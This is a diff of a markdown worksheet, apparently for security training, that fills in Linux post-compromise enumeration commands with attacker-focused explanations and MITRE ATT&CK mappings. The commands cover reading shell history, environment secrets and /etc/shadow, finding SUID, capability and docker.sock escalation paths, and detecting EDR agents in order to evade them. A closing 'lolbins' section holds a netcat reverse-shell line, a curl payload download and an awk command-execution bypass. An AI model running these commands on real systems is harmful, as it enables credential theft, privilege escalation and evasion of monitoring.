@@ -99,118 +99,173 @@ Reveals: OS/kernel version to match against known exploits; hostname for context
 MITRE: T1082  <br>
 
 ## Commands to Discover
-### 13. 
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+### 13. Sudo privileges incl NOPASSWD
+Command: `sudo -l`<br>
 
-### 14. 
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+What it does: Lists what the current user may run via sudo.<br>
+Reveals: NOPASSWD entries or exploitable binaries = direct privilege escalation.<br>
+MITRE: T1069.001, T1548.003<br>
 
-### 15. 
+### 14. Logged-in users, sessions, login history
+Command: `who; w; last; lastlog`<br>
 
-### 16. 
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+What it does: Shows current sessions and historical logins. <br>
+Reveals: Admin activity patterns and source IPs; when to stay quiet to avoid detection. <br>
+MITRE: T1033
+ 
+### 15. Shell command history
+Command: `cat ~/.bash_history` <br>
 
-### 17. 
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+What it does: Reads saved shell history. <br>
+Reveals: Credentials, hostnames, and commands typed by users — frequent source of plaintext secrets. <br>
+MITRE: T1552.003 
 
-### 18. 
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+### 16. Environment variables
+Command: `env` (process: `sudo tr '\0' '\n' < /proc/1/environ`)<br>
 
-### 19.
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+What it does: Dumps environment variables of the shell/process. <br>
+Reveals: API keys, tokens, and DB strings commonly stored in env vars. <br>
+MITRE: T1082, T1552
 
-### 20.
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+### 17. SUID and SGID binaries
+Command: `find / -perm -4000 -type f 2>/dev/null; find / -perm -2000 -type f 2>/dev/null`<br>
 
-### 21.
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+What it does: Finds binaries that run with owner/group privileges. <br>
+Reveals: Non-standard SUID binaries (GTFOBins) = local privilege escalation. <br>
+MITRE: T1083, T1548.001
 
-### 22.
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+### 18. File capabilities
+Command: `getcap -r / 2>/dev/null`<br>
 
-### 23.
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+What it does: Lists binaries with Linux capabilities set. <br>
+Reveals: cap_setuid/cap_dac_override etc. = escalation without full SUID. <br>
+MITRE: T1083
 
-### 24.
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+### 19. Scheduled tasks: cron + systemd timers
+Command: `crontab -l; cat /etc/crontab; ls -la /etc/cron.*; systemctl list-timers --all`<br>
 
-### 25.
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+What it does: Enumerates scheduled jobs and timers. <br>
+Reveals: Writable scripts run by root = escalation/persistence opportunities. <br>
+MITRE: T1053.003, T1053.006
 
-### 26.
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+### 20. Installed security tools / EDR agents
+Command: `ps aux | grep -iE 'falcon|crowd|clamav|wazuh|osquery|auditd'; systemctl list-units --type=service | grep -iE 'falcon|crowd|clamav|wazuh|osquery|auditd'`<br>
 
-### 27. 
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+What it does: Looks for running defensive agents. <br>
+Reveals: What monitoring is present so the attacker can evade or disable it. <br>
+MITRE: T1518.001
 
-### 28. 
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+### 21. Installed software package inventory
+Command: `dpkg -l` (RHEL: `rpm -qa`)<br>
 
-### 29.
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+What it does: Lists installed packages and versions. <br>
+Reveals: Vulnerable/outdated software to exploit. <br>
+MITRE: T1518
 
-### 30. 
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+### 22. Kernel version and build
+Command: `uname -a; cat /proc/version`<br>
 
-### 31. 
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+What it does: Prints kernel version and build/compiler info. <br>
+Reveals: Exact kernel for matching public privilege-escalation exploits. <br>
+MITRE: T1082
 
-### 32. 
-Command: <br>
-What it does: <br>
-Reveals: <br>
-MITRE: <br>
+### 23. Mounted filesystems and free disk space
+Command: `mount; df -h; cat /etc/fstab`<br>
+
+What it does: Shows mounts, usage, and boot-time mount config. <br>
+Reveals: Network mounts, credentials in fstab, and space for staging stolen data. <br>
+MITRE: T1082
+
+### 24. SSH keys, authorized_keys, and config
+Command: `ls -la ~/.ssh; cat ~/.ssh/authorized_keys; cat /etc/ssh/sshd_config`<br>
+
+What it does: Enumerates SSH keys and server config. <br>
+Reveals: Private keys for lateral movement and persistence via authorized_keys. <br>
+MITRE: T1552.004
+
+### 25. Password hash store — permissions and readability
+Command: `ls -l /etc/shadow; sudo cat /etc/shadow`<br>
+
+What it does: Checks shadow file perms and dumps hashes (root). <br>
+Reveals: Readable shadow = offline hash cracking of every account. <br>
+MITRE: T1003.008
+
+### 26. Authentication events / failed logins
+Command: `sudo grep -iE 'fail|invalid' /var/log/auth.log` (RHEL: `/var/log/secure`)<br>
+
+What it does: Pulls auth successes/failures from logs. <br>
+Reveals: Valid usernames, brute-force sources, and admin login patterns. <br>
+MITRE: T1087.001
+
+### 27. Running containers / docker socket permissions
+Command: `docker ps; ls -l /var/run/docker.sock`<br>
+
+What it does: Lists containers and checks runtime socket perms. <br>
+Reveals: Writable docker.sock = trivial root/host escape. <br>
+MITRE: T1613, T1611
+
+### 28. SELinux or AppArmor status
+Command: `sestatus; getenforce; sudo aa-status`<br>
+
+What it does: Reports mandatory-access-control state. <br>
+Reveals: Permissive/disabled MAC removes a key barrier to exploitation. <br>
+MITRE: T1518.001
+
+### 29. Exported NFS / network file shares
+Command: `cat /etc/exports; sudo exportfs -v; showmount -e localhost`<br>
+
+What it does: Lists NFS exports and their options. <br>
+Reveals: no_root_squash exports = remote root file writes/escalation. <br>
+MITRE: T1135
+
+### 30. Hostname, FQDN, and domain membership
+Command: `hostname -f; hostnamectl; cat /etc/hosts; realm list`<br>
+
+What it does: Shows machine identity and any domain join. <br>
+Reveals: AD/LDAP domain membership opens enterprise-wide attack paths. <br>
+MITRE: T1016, T1082
+
+### 31. World-writable files and directories
+Command: `find / -xdev -type d -perm -0002 2>/dev/null; find / -xdev -type f -perm -0002 2>/dev/null`<br>
+
+What it does: Finds world-writable paths in system locations. <br>
+Reveals: Writable scripts/configs run by privileged processes = escalation/persistence. <br>
+MITRE: T1083
+
+### 32. Files opened by processes (incl deleted-but-open)
+Command: `sudo lsof -nP; sudo lsof +L1`<br>
+
+What it does: Lists open file handles, including unlinked files. <br>
+Reveals: Open logs/sockets and deleted-but-running malware or secrets still held in memory. <br>
+MITRE: T1083
+
+## Additional lolbins
+### 1. curl 
+**Command**: `curl -s -o /tmp/f http://host/f`
+**Gathers**: Pulls files from / pushes files to remote hosts.
+**Why an attacker wants it**: Download tooling and exfiltrate data using a trusted, preinstalled binary (no custom uploads).
+**MITRE**: T1105, T1048
+
+### 2. nc
+* **Command**: `nc -zv target 1-1024, nc -e /bin/sh host port`
+* **Gathers**: Port state on remote hosts; raw TCP/UDP channels.
+* **Why an attacker wants it**: Internal port scanning, banner grabbing, and reverse shells / C2 without extra software.
+* **MITRE**: T1046, T1095
+
+### 3. awk
+* **Command**: `awk 'BEGIN{system("id")}' , awk '{print}' /etc/passwd`
+* **Gathers**: Reads arbitrary files and executes commands.
+* **Why an attacker wants it**: File read and command execution in restricted shells (classic GTFOBins bypass).
+* **MITRE**: T1059.004, T1083
+
+### 4. getent
+* **Command**: `getent passwd` , `getent group` , `getent hosts`
+* **Gathers**: User/group/host data from all NSS backends, including LDAP/AD.
+* **Why an attacker wants it**: Enumerates directory accounts/hosts beyond local files when the box is domain-joined.
+* **MITRE**: T1087, T1069
+
+### 5. dig
+* **Command**: `dig any domain.local` , `dig axfr domain.local @dns` , `host -l domain.local`
+* **Gathers**: DNS records and (if misconfigured) full zone transfers.
+* **Why an attacker wants it**: Maps internal hosts and services from DNS for targeting and lateral movement.
+* **MITRE**: T1016, T1018, T1590
